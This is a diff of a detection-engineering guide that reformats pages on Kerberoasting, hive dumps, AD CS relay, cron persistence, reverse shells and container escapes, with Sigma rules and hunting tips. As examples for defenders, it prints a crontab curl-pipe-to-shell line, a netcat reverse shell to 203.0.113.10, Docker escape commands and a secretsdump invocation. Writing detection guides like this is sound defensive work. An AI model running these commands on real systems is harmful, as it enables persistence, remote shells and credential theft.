 The rule has one gap you cannot tune away. A roast that asks for AES tickets looks like normal traffic. Dropping the encryption condition would alert on every service ticket in the domain. A [honey SPN](https://detection.studio/docs/deeper/honeytokens) covers that case with no threshold at all, because legitimate users have no reason to request its ticket, so deploy both.
 
-Accounts with Kerberos preauthentication turned off leak a crackable hash with no service ticket at all, through event 4768 instead of 4769. [AS-REP roasting](https://detection.studio/docs/deeper/asrep-roasting) covers that variant.
+Accounts with Kerberos preauthentication turned off leak a crackable hash with no service ticket at all, through event 4768 instead of 4769.
+
+- [AS-REP roasting](https://detection.studio/docs/deeper/asrep-roasting): The variant for accounts without pre-authentication.
 
 ## Hunting tips
 
@@ -18081,7 +18308,11 @@ Source: https://detection.studio/docs/deeper/hive-dumps
 
 ## Three hives, two routes
 
-The SAM hive holds the local account hashes, SECURITY holds LSA secrets and cached domain logons, and SYSTEM holds the boot key that decrypts both. With all three, an attacker runs Impacket's `secretsdump.py -sam sam.save -system system.save -security security.save LOCAL` on their own machine without touching LSASS, which matters to them because LSASS access is where most endpoint products watch hardest.
+The SAM hive holds the local account hashes, SECURITY holds LSA secrets and cached domain logons, and SYSTEM holds the boot key that decrypts both. With all three, an attacker runs Impacket's `secretsdump.py` on their own machine without touching LSASS, which matters to them because LSASS access is where most endpoint products watch hardest.
+
+```bash
+secretsdump.py -sam sam.save -system system.save -security security.save LOCAL
+```
 
 | Route | Command line |
 | --- | --- |
@@ -18256,7 +18487,13 @@ The process rule pages at high on workstations and servers alike, because a hive
 
 ## Hunting tips
 
-A hive save run through Impacket's `wmiexec.py` carries its own fingerprint, as the tool wraps every command as `cmd.exe /Q /c <command> 1> \\127.0.0.1\ADMIN$\__<time> 2>&1`, and Mandiant's UNC3313 write-up shows three `reg save` lines with the same `__1637143994.2306612` suffix. The number is the Unix time `wmiexec.py` started, set once per run. You can search that string across your fleet to find every command the operator sent in the same session.
+A hive save run through Impacket's `wmiexec.py` carries its own fingerprint, as the tool wraps every command the same way:
+
+```batch
+cmd.exe /Q /c <command> 1> \\127.0.0.1\ADMIN$\__<time> 2>&1
+```
+
+Mandiant's UNC3313 write-up shows three `reg save` lines with the same `__1637143994.2306612` suffix. The number is the Unix time `wmiexec.py` started, set once per run. You can search that string across your fleet to find every command the operator sent in the same session.
 
 ## Prevention and testing
 
@@ -18418,7 +18655,9 @@ The account field converts differently per backend. Check it before you deploy. 
 
 Your rule can't see one route at all. An operator who opens `ntdsutil` interactively types `ifm` at a prompt, so the process creation event shows a bare `ntdsutil.exe` with no arguments. SigmaHQ's [ntdsutil invocation rule](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_ntdsutil_usage.yml) covers that by alerting on every run at `medium`. `copy` is built into `cmd.exe`, so typed at an open prompt it starts no process to log. On domain controllers, deploy both, the rule above to page and the invocation rule as a low-volume hunting feed, because admins only run `ntdsutil` a few times a year. Pair them with [shadow copy creation](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_susp_shadow_copies_creation.yml) on domain controllers, where nothing else should call `vssadmin create shadow`. Attackers who delete their snapshot afterwards also trip the [shadow copy deletion](https://detection.studio/docs/deeper/shadow-copies) rule.
 
-On your member servers and workstations, the equivalent prize is the local SAM database, which an operator copies with `reg save` or from a shadow copy. [Registry hive dumps](https://detection.studio/docs/deeper/hive-dumps) covers those routes.
+On your member servers and workstations, the equivalent prize is the local SAM database, which an operator copies with `reg save` or from a shadow copy.
+
+- [Registry hive dumps](https://detection.studio/docs/deeper/hive-dumps): Both routes to the local SAM database.
 
 ## Hunting tips
 
@@ -19039,7 +19278,10 @@ The encodings come from Elastic's [web server SSRF rule](https://github.com/elas
 
 IMDSv2 blocks the classic SSRF, because the token needs a `PUT` and IMDSv2 rejects token requests carrying `X-Forwarded-For`, as [Hacking the Cloud](https://github.com/Hacking-the-Cloud/hackingthe.cloud/blob/main/content/aws/general-knowledge/intro_metadata_service.md) explains. Its default hop limit of 1 also keeps containers on bridge networking away from the service, though Amazon Linux 2023 images raise the limit to 2. It does nothing against an attacker who already runs code on the instance, so keep the process rule above.
 
-An attacker often spends stolen instance credentials on something that lasts longer than the session token. [IAM persistence](https://detection.studio/docs/deeper/iam-persistence) covers new access keys and users created with them, and [SSH keys](https://detection.studio/docs/deeper/ssh-keys) covers keys pushed to instances through the metadata service and EC2 Instance Connect.
+An attacker often spends stolen instance credentials on something that lasts longer than the session token.
+
+- [IAM user backdoors](https://detection.studio/docs/deeper/iam-persistence): New access keys and users created with the stolen credentials.
+- [SSH authorized keys](https://detection.studio/docs/deeper/ssh-keys): Keys pushed through the metadata service and EC2 Instance Connect.
 
 ## Cloud-side tips
 
@@ -19418,14 +19660,19 @@ Allow by issuing CA rather than by account, as the whole attack is a certificate
 
 These go past the two rules above, with the cheapest first.
 
-- SigmaHQ's [Certighost rule](https://github.com/SigmaHQ/sigma/blob/master/rules-emerging-threats/2026/Exploits/CVE-2026-54121/win_security_adcs_certighost_cert_issued_via_chase.yml) spells out that Group Policy alone isn't enough. You need `CA\AuditFilter` set on the CA and `auditpol /set /subcategory:"Certification Services" /success:enable` before 4886 and 4887 appear.
+- SigmaHQ's [Certighost rule](https://github.com/SigmaHQ/sigma/blob/master/rules-emerging-threats/2026/Exploits/CVE-2026-54121/win_security_adcs_certighost_cert_issued_via_chase.yml) spells out that Group Policy alone isn't enough. Events 4886 and 4887 appear once `CA\AuditFilter` is set on the CA and this subcategory is on:
+  ```batch
+  auditpol /set /subcategory:"Certification Services" /success:enable
+  ```
 - PSPKIAudit's `Get-CertRequest -HasSAN` pulls every issued request with a SAN and shows `RequesterProcessName`, which reads `Certify.exe` in its own example. Run it on a schedule and diff the output.
 - Certipy's web request posts to `/certsrv/certfnsh.asp`. A `POST` there whose `cs-username` ends in `$` is a machine account requesting a certificate through a browser page, which is rare outside a relay.
-- An NTLM network logon (event 4624, logon type 3) for a domain controller's machine account on the CA, from an address that isn't that domain controller, is the relay itself. The [pass-the-hash page](https://detection.studio/docs/deeper/pass-the-hash) covers the same NTLM fields.
+- An NTLM network logon (event 4624, logon type 3) for a domain controller's machine account on the CA, from an address that isn't that domain controller, is the relay itself.
 - [PassTheCert](https://github.com/AlmondOffSec/PassTheCert) skips Kerberos and signs in to LDAP over TLS with the certificate, so no 4768 follows. Look for event 4624 on domain controllers with `LogonProcessName` `Schannel`, and check each account and address against your known certificate users.
 - PetitPotam reaches the domain controller over the `lsarpc` pipe, and SigmaHQ has rules for it on event 5145 and in Zeek DCE/RPC logs (listed below).
 - Events 4898 and 4899 carry the template content, and a template that gains `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` with a client authentication EKU has just become ESC1.
 - Since KB5014754, domain controllers log `Kdcsvc` events in the System log when a certificate has no strong mapping (39) or carries a SID for a different account (41), per Microsoft's KB.
+
+- [Pass the hash](https://detection.studio/docs/deeper/pass-the-hash): The same NTLM logon fields, for a stolen hash.
 
 > [!WARNING] Revoke the certificate
 > A password reset doesn't stop a stolen certificate. Revoke it by `RequestId` on the CA.
@@ -19585,7 +19832,11 @@ The filter follows the two exclusions in Elastic's [prebuilt rule](https://githu
 - Group 5136 on `ObjectDN` and look for a "Value Added" and a "Value Deleted" by the same `SubjectUserName` within a few minutes. That pair is Certipy's `shadow auto` and pyWhisker's `remove`, and an enrollment flow doesn't do it.
 - Event 4768 carries `CertIssuerName`, `CertSerialNumber` and `CertThumbprint` when the request used a certificate, per Microsoft's event documentation. Search for accounts that get a certificate TGT for the first time in 30 days and join them to a 5136 on the same account in the hour before. SigmaHQ's [PetitPotam Suspicious Kerberos TGT Request](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/security/win_security_petitpotam_susp_tgt_request.yml) shows the `CertThumbprint` pattern for computer accounts.
 - Whisker writes a self-signed certificate. If your 4768 events show a certificate issuer for key trust logons, an issuer that matches none of your enterprise CAs should alert on Tier 0 accounts. Windows Hello for Business key trust [also signs in with a self-signed certificate](https://learn.microsoft.com/en-us/windows/security/identity-protection/hello-for-business/how-it-works-authentication), so leave out the accounts enrolled in it.
-- Run `Get-ADObject -LDAPFilter '(msDS-KeyCredentialLink=*)' -Properties msDS-KeyCredentialLink` to list every object with a key. A key on a domain controller, a service account or an admin without a Windows Hello enrollment is a finding by itself, and you can use the list as a [baseline](https://detection.studio/docs/baselining#baselining-a-behaviour-rule) for the rule's alerts.
+- List every object with a key:
+  ```powershell
+  Get-ADObject -LDAPFilter '(msDS-KeyCredentialLink=*)' -Properties msDS-KeyCredentialLink
+  ```
+  A key on a domain controller, a service account or an admin without a Windows Hello enrollment is a finding by itself, and you can use the list as a [baseline](https://detection.studio/docs/baselining#baselining-a-behaviour-rule) for the rule's alerts.
 - Give a [honeytoken](https://detection.studio/docs/deeper/honeytokens) admin account an ACL that BloodHound shows as writable from a help desk group, and alert on any 5136 on that object.
 - Process and script block rules for `Whisker.exe`, `Invoke-Whisker`, `certipy shadow` and DSInternals' `Get-ADKeyCredential -Certificate` catch the run when it happens on a host with EDR (endpoint detection and response). pyWhisker and Certipy from a Linux box leave only the directory events.
 
@@ -19784,7 +20035,9 @@ Generate the domain controller list the way the [DCSync page](https://detection.
 - Detailed File Share auditing on a domain controller logs each SYSVOL and NETLOGON read by domain members. Keep only events whose `ShareName` ends in `IPC$` in your Windows Event Forwarding subscription or forwarder config, and the cost drops to a fraction.
 - A coerced domain controller opens SMB (445) or, through the WebClient service, HTTP (80) to the listener. Domain controllers rarely start SMB sessions to workstation subnets, so a firewall or Sysmon event 3 rule for that direction catches coercion methods you haven't heard of yet.
 - Zeek's `dce_rpc.log` records the operation name, so `operation` starting with `efs` against a domain controller names the call even when it came over `lsarpc`.
-- After an ESC8 relay (NTLM relayed to AD CS web enrollment) the attacker asks for a TGT with the stolen certificate, which shows up as event 4768 for a computer account with a `CertThumbprint`. SigmaHQ's PetitPotam TGT rule below covers that step. See [AS-REP roasting](https://detection.studio/docs/deeper/asrep-roasting) for more on reading 4768.
+- After an ESC8 relay (NTLM relayed to AD CS web enrollment) the attacker asks for a TGT with the stolen certificate, which shows up as event 4768 for a computer account with a `CertThumbprint`. SigmaHQ's PetitPotam TGT rule below covers that step.
+
+- [AS-REP roasting](https://detection.studio/docs/deeper/asrep-roasting): More on reading event 4768.
 
 ## Prevention and testing
 
@@ -20515,7 +20768,9 @@ filter:
   condition: not selection
 ```
 
-The filter trusts the NTP daemon, so an attacker who repoints it at their own server gets through. [NTP hijacking](https://detection.studio/docs/deeper/ntp-hijacking#hunting-time-source-changes) has the rule for that configuration change.
+The filter trusts the NTP daemon, so an attacker who repoints it at their own server gets through.
+
+- [Hunting time source changes](https://detection.studio/docs/deeper/ntp-hijacking#hunting-time-source-changes): The rule for a changed time server.
 
 ### Backward jumps in the journal
 
@@ -20745,7 +21000,11 @@ The VMware exclusion follows Elastic's prebuilt rule, which allows that exact DL
 
 The registry rule covers persistence. For repointed clocks, these are the places to look.
 
-- `w32tm /config /manualpeerlist:<server> /syncfromflags:manual /update` is the normal way to set a peer, and in a domain it belongs on the PDC emulator. A process rule on `w32tm.exe` with `/manualpeerlist` or `/syncfromflags` is quiet enough to alert on. Treat a hit on any host other than the PDC emulator as hostile until someone owns it.
+- The normal way to set a peer is `w32tm`, and in a domain it belongs on the PDC emulator:
+  ```batch
+  w32tm /config /manualpeerlist:<server> /syncfromflags:manual /update
+  ```
+  A process rule on `w32tm.exe` with `/manualpeerlist` or `/syncfromflags` is quiet enough to alert on. Treat a hit on any host other than the PDC emulator as hostile until someone owns it.
 - The same settings live under `W32Time\Parameters` (`NtpServer` and `Type`), and Group Policy writes its copy under `HKLM\SOFTWARE\Policies\Microsoft\W32Time\Parameters`. A domain member switched from `NT5DS` (sync from the domain hierarchy) to `NTP` with a public peer has left the domain's time chain.
 - On the PDC emulator, an upstream change moves the whole domain, since every member follows the hierarchy. Check the `MaxPosPhaseCorrection` and `MaxNegPhaseCorrection` values there as well, as they cap how far one sync can move the clock, and a widened cap is a setup step for a large jump.
 - On Linux, watch writes to `/etc/chrony.conf`, `/etc/chrony/chrony.conf`, `/etc/ntp.conf` and `/etc/systemd/timesyncd.conf`, and run `chronyc sources` on a suspect host to see the live peer. The rule below needs an EDR (endpoint detection and response) file sensor that reports changes to existing files. Sysmon for Linux [reports new files only](https://detection.studio/docs/sources/linux-macos#linux-file-creation), so it misses an in-place edit of any of these. Put an auditd `-p wa` watch on them instead.
@@ -22019,7 +22278,9 @@ The false positives come from backup products, which create a snapshot, read fro
 
 Run this rule at `high` on every Windows host and route it to whoever on your team can isolate a host within minutes. Treat hits on two hosts in the same minute as an incident. Ransomware that deletes snapshots from its own process, through COM, gets past this rule, and the [next section](#closing-the-remaining-gaps) covers it.
 
-Shadow copies are also a read path, because an operator who creates one can copy the locked SAM, SYSTEM and SECURITY hives out of it. [Registry hive dumps](https://detection.studio/docs/deeper/hive-dumps) covers that route.
+Shadow copies are also a read path, because an operator who creates one can copy the locked SAM, SYSTEM and SECURITY hives out of it.
+
+- [Registry hive dumps](https://detection.studio/docs/deeper/hive-dumps): The same hives, copied from a snapshot or saved with reg.exe.
 
 ## Closing the remaining gaps
 
@@ -23153,7 +23414,14 @@ transformations:
       requestObject.: kubernetes.audit.requestObject.
 ```
 
-Look at the Splunk tab before you deploy it. The converter writes `requestObject.spec.containers.securityContext.privileged`, while Splunk's JSON extraction names that field `requestObject.spec.containers{}.securityContext.privileged`. Add a `field_name_mapping` for your Splunk index the same way the ES|QL pipeline above adds Elastic's `kubernetes.audit.` prefix. Without it the privileged half of the rule matches nothing and does not error.
+Look at the Splunk tab before you deploy it. The converter's field name and the one Splunk's JSON extraction gives differ by a pair of braces:
+
+```text
+requestObject.spec.containers.securityContext.privileged    # converter
+requestObject.spec.containers{}.securityContext.privileged  # Splunk
+```
+
+Add a `field_name_mapping` for your Splunk index the same way the ES|QL pipeline above adds Elastic's `kubernetes.audit.` prefix. Without it the privileged half of the rule matches nothing and does not error.
 
 ## Expected exec and privileged pods
 
@@ -23179,7 +23447,9 @@ The on-call group stays out of this filter on purpose. An engineer exec-ing into
 
 ## Severity and blind spots
 
-The combined rule runs at high, which suits privileged workloads. If exec is routine in your clusters, move `selection_exec` to a rule of its own at medium. An audit policy that logs pods at the `Metadata` level keeps the verb and `objectRef` but drops `requestObject`, so check yours before trusting the privileged half. That half matches `create` only, so a `patch` that makes an existing Deployment privileged gets past it. The rule also misses an attacker who already runs code on a node, because `crictl exec` or `nsenter` there does not touch the API server. Runtime sensors such as Falco or Tetragon cover that gap, and [container escapes](https://detection.studio/docs/deeper/container-escape) covers what a privileged pod does next on the node.
+The combined rule runs at high, which suits privileged workloads. If exec is routine in your clusters, move `selection_exec` to a rule of its own at medium. An audit policy that logs pods at the `Metadata` level keeps the verb and `objectRef` but drops `requestObject`, so check yours before trusting the privileged half. That half matches `create` only, so a `patch` that makes an existing Deployment privileged gets past it. The rule also misses an attacker who already runs code on a node, because `crictl exec` or `nsenter` there does not touch the API server. Runtime sensors such as Falco or Tetragon cover that gap.
+
+- [Container escapes](https://detection.studio/docs/deeper/container-escape): What a privileged pod does next on the node.
 
 ## Hunting tips
 
@@ -23348,13 +23618,22 @@ filter:
 
 ## Backend support for fieldref
 
-Check the tabs, as each backend treats `fieldref` differently. ES|QL compares the two columns, and SQLite wraps the comparison in `COALESCE` so a missing field counts as "not equal". Splunk's backend 3.2 converts the original rule to a `where` clause but refuses the fixed one with `ORing FieldRef matching is not yet supported by Splunk backend`, so in Splunk deploy each `selection_*` as its own rule. The Kusto backend refuses `fieldref` outright, so Sentinel needs a hand-written `where tostring(parse_json(ResponseElements).accessKey.userName) != UserIdentityUserName` against the `AWSCloudTrail` table. Backends also disagree on whether a missing field fails the comparison or yields a null. Test the assumed-role event in your SIEM before you trust either behaviour.
+Check the tabs, as each backend treats `fieldref` differently. ES|QL compares the two columns, and SQLite wraps the comparison in `COALESCE` so a missing field counts as "not equal". Splunk's backend 3.2 converts the original rule to a `where` clause but refuses the fixed one with `ORing FieldRef matching is not yet supported by Splunk backend`, so in Splunk deploy each `selection_*` as its own rule. The Kusto backend refuses `fieldref` outright, so Sentinel needs a hand-written condition on the `AWSCloudTrail` table:
+
+```kql [Hand-written: Sentinel]
+AWSCloudTrail
+| where tostring(parse_json(ResponseElements).accessKey.userName) != UserIdentityUserName
+```
+
+Backends also disagree on whether a missing field fails the comparison or yields a null, so test the assumed-role event in your SIEM before you trust either behaviour.
 
 ## Severity and blind spots
 
 This rule runs at high severity, and its volume follows the number of IAM users you still have. The best long-term fix is to have fewer of them. Once your staff sign in through IAM Identity Center, few long-term credentials are left to backdoor, and you can page on any `CreateAccessKey`.
 
-The rule misses persistence through roles. A trust policy that names the attacker's own AWS account, set with `CreateRole` or with `UpdateAssumeRolePolicy` on an existing role, gives them a way back with no credentials in yours. It also misses an inline `PutUserPolicy` with `"Action": "*"`, which grants the same rights as `AdministratorAccess`. Each deserves a separate rule, and the [identity-grouped correlation](https://detection.studio/docs/deeper/identity-grouping) catches the enumeration that usually comes earlier.
+The rule misses persistence through roles. A trust policy that names the attacker's own AWS account, set with `CreateRole` or with `UpdateAssumeRolePolicy` on an existing role, gives them a way back with no credentials in yours. It also misses an inline `PutUserPolicy` with `"Action": "*"`, which grants the same rights as `AdministratorAccess`. Each deserves a separate rule.
+
+- [Group by identity](https://detection.studio/docs/deeper/identity-grouping): Catch the enumeration that usually comes earlier.
 
 ## Second key on one user
 
@@ -24449,7 +24728,13 @@ level: high
 ]
 ```
 
-**Sign-ins with no issuance.** A forged token doesn't pass through AD FS, so Entra sees a federated sign-in that has no event 1202 (fresh credential validation) or 1200 (token issued) on your farm around the same time. MITRE's analytic for T1606.002 suggests this correlation, along with tokens whose lifetime, issuer or claims differ from your baseline. These events need extra setup on every AD FS server: the `Generate security audits` right for the AD FS service account, `auditpol /set /subcategory:"Application Generated" /success:enable /failure:enable`, and success and failure audits ticked in the Federation Service properties. `Set-AdfsProperties -AuditLevel` defaults to Basic, which still logs 1200 and 1202. Write this hunt as a SIEM join on user and a 10-minute window, as Sigma correlations can't express "absent".
+**Sign-ins with no issuance.** A forged token doesn't pass through AD FS, so Entra sees a federated sign-in that has no event 1202 (fresh credential validation) or 1200 (token issued) on your farm around the same time. MITRE's analytic for T1606.002 suggests this correlation, along with tokens whose lifetime, issuer or claims differ from your baseline. These events need extra setup on every AD FS server: the `Generate security audits` right for the AD FS service account, success and failure audits ticked in the Federation Service properties, and this audit subcategory:
+
+```batch
+auditpol /set /subcategory:"Application Generated" /success:enable /failure:enable
+```
+
+`Set-AdfsProperties -AuditLevel` defaults to Basic, which still logs 1200 and 1202. Write this hunt as a SIEM join on user and a 10-minute window, as Sigma correlations can't express "absent".
 
 **Other ways to the certificate.** The DKM read is one half of the theft, and the encrypted certificate is the other.
 
@@ -24527,7 +24812,13 @@ Source: https://detection.studio/docs/deeper/cron-persistence
 
 ## Persistence without root
 
-Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, `(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -`, which needs no privileges because every user may own a crontab. A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
+Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, which needs no privileges because every user may own a crontab:
+
+```bash
+(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -
+```
+
+A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
 
 Both leave the same trace on disk, a new file in a directory the scheduler reads. That makes `file_event` from Sysmon for Linux or Elastic Defend the source to build on. One rule catches the `crontab` command, a new file in `/etc/cron.d/` and a dropped timer unit, while a process rule has to guess every command that might write those files. Sysmon for Linux reports [new files only](https://detection.studio/docs/sources/linux-macos#linux-file-creation). For lines appended to a file that already exists, put an auditd `-p wa` watch on `/etc/crontab`, `/etc/cron.d/` and the other cron directories that your configuration management rarely touches, and alert on the watch's key next to this rule.
 
@@ -24643,7 +24934,18 @@ Hosts without a file sensor still have one signal. When `crontab` installs a new
 
 If your fleet runs on Puppet or Ansible, a new crontab owned by root is routine. Keep this rule at medium and add a second one at high with `User` values for web and database service accounts. Baseline application jobs first, as [Nextcloud's admin manual](https://docs.nextcloud.com/server/stable/admin_manual/configuration_server/background_jobs_configuration.html) runs its background jobs from the web server user's crontab.
 
-For a one-off hunt across hosts without a file sensor, list what already exists. `systemctl list-timers --all` and `ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null` show the system side, and `find / -path '*/systemd/user/*.timer' 2>/dev/null` finds user timers, which `list-timers` only shows with `--user` when you run it as their owner. Read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
+For a one-off hunt across hosts without a file sensor, list what already exists:
+
+```bash
+# System timers and crontabs
+systemctl list-timers --all
+ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null
+
+# User timers
+find / -path '*/systemd/user/*.timer' 2>/dev/null
+```
+
+`list-timers` only shows user timers with `--user`, run as their owner. Read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
 
 ## Hunting tips
 
@@ -24836,7 +25138,13 @@ Sysmon for Linux reports [new files only](https://detection.studio/docs/sources/
 
 ## Hunting new fingerprints
 
-Every key login writes a line such as `Accepted publickey for root from 203.0.113.24 port 52144 ssh2: ED25519 SHA256:...` to `/var/log/auth.log` or `/var/log/secure`. The fingerprint identifies the key. A key that logs in to an account for the first time deserves a look even when the file write wasn't logged. The search below is hand-written for the Splunk Add-on for Unix and Linux's `linux_secure` sourcetype and was not produced by a converter.
+Every key login writes a line to `/var/log/auth.log` or `/var/log/secure`:
+
+```text
+Accepted publickey for root from 203.0.113.24 port 52144 ssh2: ED25519 SHA256:...
+```
+
+The fingerprint identifies the key, and a key that logs in to an account for the first time deserves a look even when the file write wasn't logged. The search below is hand-written for the Splunk Add-on for Unix and Linux's `linux_secure` sourcetype and was not produced by a converter.
 
 ```spl
 index=linux sourcetype=linux_secure "Accepted publickey"
@@ -25050,7 +25358,13 @@ level: high
 
 The last group looks at the shell from the other end. PHP and Python payloads open the socket in the interpreter and then start `sh -i` or `bash -i` with the socket as its input. The attacker can obfuscate the payload text any way they like. The child is still an interactive shell whose parent is an interpreter or a network tool. A Perl one-liner that ends in `exec` escapes this group unless it forks first, because the shell replaces the Perl process and keeps Perl's parent. A web server's PHP process has no reason to start an interactive shell, and neither has `socat` outside a few admin scripts.
 
-The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead, as in `mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f`. Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag. Pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
+The OpenBSD netcat that Ubuntu ships has no `-e`, so attackers on Ubuntu pipe a named pipe through it instead:
+
+```bash
+mkfifo /tmp/f; nc 203.0.113.10 443 < /tmp/f | sh > /tmp/f
+```
+
+Neither rule on this page sees that one, because `nc` holds the socket and has no suspicious flag. Pair them with SigmaHQ's [Named Pipe Created Via Mkfifo](https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_mkfifo_named_pipe_creation.yml).
 
 > [!TIP] Run it in the lab
 > [The reverse shell test in the lab](https://detection.studio/?lab=reverse-shell) runs four commands in a Linux guest in your browser and grades this rule on the process events built from auditd's `EXECVE` records. Its third step repeats the redirection inside a script, where the running shell opens the socket and you get no command line to match.
@@ -25116,7 +25430,9 @@ Relay tools take the attacker's address out of the picture. Microsoft's November
 
 ## Prevention and testing
 
-Most servers have a short list of addresses they need to reach. Allow those and drop the rest of the outbound traffic, and a reverse shell has nowhere to connect. The [egress page](https://detection.studio/docs/deeper/egress) covers the system tools that still reach out.
+Most servers have a short list of addresses they need to reach. Allow those and drop the rest of the outbound traffic, and a reverse shell has nowhere to connect.
+
+- [Network egress](https://detection.studio/docs/deeper/egress): The system tools that still reach out.
 
 To test, send a shell to an address with no host behind it. `timeout` ends it after three seconds.
 
@@ -25307,7 +25623,13 @@ This one stays at medium. Sanitizers, `faketime` and some game launchers set `LD
 
 Watching `/etc/ld.so.preload` assumes the rootkit uses that file. Elastic's [Dynamic Linker Copy](https://github.com/elastic/detection-rules/blob/main/rules/linux/persistence_dynamic_linker_backup.toml) rule describes Linux malware that copies the loader binary, `ld-linux-x86-64.so.2`, before patching the loader to preload its own library, and cites Intezer's research on OrBit. Its sequence matches `cp`, `rsync` or `mv` taking the loader as an argument, followed by the same process creating a `.so` file within a minute.
 
-Add auditd watches on the real loader files your distributions ship, such as `-w /usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 -p wa -k ld_preload`, so a write to the loader carries the same key as the fixed rule. A glibc update writes there too, so filter it by the package manager's `exe` the way the APM agent is filtered above.
+Add auditd watches on the real loader files your distributions ship, so a write to the loader carries the same key as the fixed rule.
+
+```text
+-w /usr/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 -p wa -k ld_preload
+```
+
+A glibc update writes there too, so filter it by the package manager's `exe` the way the APM agent is filtered above.
 
 ## Checking a suspect host
 
@@ -25374,7 +25696,15 @@ Source: https://detection.studio/docs/deeper/container-escape
 
 ## From container root to host root
 
-A container shares the host's kernel, so the boundary is a set of namespaces, capabilities and seccomp filters. `--privileged` grants every capability, drops the seccomp and AppArmor profiles and exposes the host's devices. An attacker who reaches a container with the Docker socket mounted, or a user in the `docker` group, doesn't need a kernel exploit. `docker run --privileged -v /:/host -it alpine chroot /host` gives a root shell on the host's filesystem, and `docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -i -n sh` puts them in the mount, UTS, IPC and network namespaces of the host's init process.
+A container shares the host's kernel, so the boundary is a set of namespaces, capabilities and seccomp filters. `--privileged` grants every capability, drops the seccomp and AppArmor profiles and exposes the host's devices. An attacker who reaches a container with the Docker socket mounted, or a user in the `docker` group, doesn't need a kernel exploit. One command is enough:
+
+```bash
+# A root shell on the host's filesystem
+docker run --privileged -v /:/host -it alpine chroot /host
+
+# The mount, UTS, IPC and network namespaces of the host's init process
+docker run --privileged --pid=host -it alpine nsenter -t 1 -m -u -i -n sh
+```
 
 All of these run as ordinary processes on the host kernel, so Sysmon for Linux, auditd and Elastic Defend on the host record them, including the `nsenter` that runs inside the new container. That makes host process creation the right source, whichever runtime started the container.
 
@@ -25833,7 +26163,10 @@ These SigmaHQ rules match single recon commands. None of them counts tempo, so u
 Source: https://detection.studio/docs/deeper/agent-banners
 
 > [!TIP] Page summary
-> - Match labelled `echo` banners chained to another command: `CommandLine|re: 'echo ['"]?(===|---)[A-Z][A-Z0-9_]*(===|---)['"]? *(;|&&|\|\|)'`.
+> - Match labelled `echo` banners chained to another command:
+>   ```yaml
+>   CommandLine|re: 'echo ['"]?(===|---)[A-Z][A-Z0-9_]*(===|---)['"]? *(;|&&|\|\|)'
+>   ```
 > - Match numbered task identifiers such as `i39350_secrets` with a second `re` selection.
 > - Exclude your CI runner with a [filter file](https://detection.studio/docs/filtering) on user and parent image together, then count matches per host with an `event_count` correlation.
 >
@@ -26749,10 +27082,12 @@ Your mail backup and journaling apps will cross five mailboxes every run. Add th
 
 - Pull every service principal that holds `full_access_as_app`, `EWS.AccessAsUser.All` or a Graph `Mail.*` app role, with its owner and last sign-in. Anything without a living owner is the legacy test app in your tenant.
 - Join `Add app role assignment to service principal` to `AADServicePrincipalSignInLogs` on the app, and look at the first sign-in after the grant. A first sign-in from a residential ISP address is the pattern Microsoft describes.
-- Check test, dev and acquired tenants for accounts without MFA and for apps trusted by production. The Entra ID [hardening controls](https://detection.studio/docs/sources/entra-id#hardening-controls-and-their-events) list the events that show MFA or Conditional Access being weakened.
+- Check test, dev and acquired tenants for accounts without MFA and for apps trusted by production.
 - Hunt for `Add user` followed by `Consent to application` from the same new account within a day. Microsoft says the actor created a user only to grant consent.
 - Audit who holds the `ApplicationImpersonation` role on Exchange Server. Microsoft's 2024 guidance names it, and Exchange Online [retired it](https://techcommunity.microsoft.com/blog/exchange/retirement-of-rbac-application-impersonation-in-exchange-online/4062671) in 2025.
 - Use `MailItemsAccessed` to scope what was read once you have the app ID. Group by `MailboxOwnerUPN` and `ClientIPAddress`, as IOC lists of proxy addresses won't help here.
+
+- [Entra ID hardening controls](https://detection.studio/docs/sources/entra-id#hardening-controls-and-their-events): Events that show MFA or Conditional Access being weakened.
 
 ## Lab plan
 
@@ -27007,7 +27342,11 @@ filter:
 - Join the three events. A 4741 by a user, a 5136 naming the new account's SID within the hour, and a 4769 with that account in `TransmittedServices` is the full chain, and each one alone is a weaker alert.
 - Read `TargetUserName` on S4U2Proxy tickets. Delegation to a workstation as `Administrator` or a Tier 0 account is rare in most domains, and you can put those accounts in "Protected Users", though KrbRelayUp's README says its S4U2Self path bypasses that for local escalation.
 - On the target host, look for a loopback Kerberos network logon (4624 from `127.0.0.1` or `::1`) followed by a 4697 service install in the same logon session. Elastic ships that pairing as a rule for KrbRelayUp's last step.
-- List RBCD links with `Get-ADComputer -LDAPFilter '(msDS-AllowedToActOnBehalfOfOtherIdentity=*)'` and review each one. An entry naming a computer account that a user created is a finding.
+- List RBCD links and review each one:
+  ```powershell
+  Get-ADComputer -LDAPFilter '(msDS-AllowedToActOnBehalfOfOtherIdentity=*)'
+  ```
+  An entry naming a computer account that a user created is a finding.
